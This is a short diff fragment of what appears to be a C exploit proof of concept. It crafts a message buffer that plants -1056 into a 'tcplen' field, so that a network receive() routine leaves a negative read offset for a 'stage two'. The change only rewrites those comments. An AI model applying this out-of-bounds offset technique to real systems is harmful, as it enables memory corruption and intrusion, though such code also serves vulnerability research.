@@ -112,8 +112,8 @@ int main(int argc, char** argv)
         put16(&one[2], 0); // code: not MsgUDPLinkEstablished
         if (strcmp(cas, "write") == 0)
         {
-            // last four body bytes land in tcplen; receive() then adds 1024,
-            // so plant -1040 to leave the read offset at -16 for stage two
+            // last four body bytes land in tcplen before receive() adds the
+            // recv size; plant -1056 so a full 1024-byte read leaves -32
             one[1024] = 0xe0;
             one[1025] = 0xfb;
             one[1026] = 0xff;
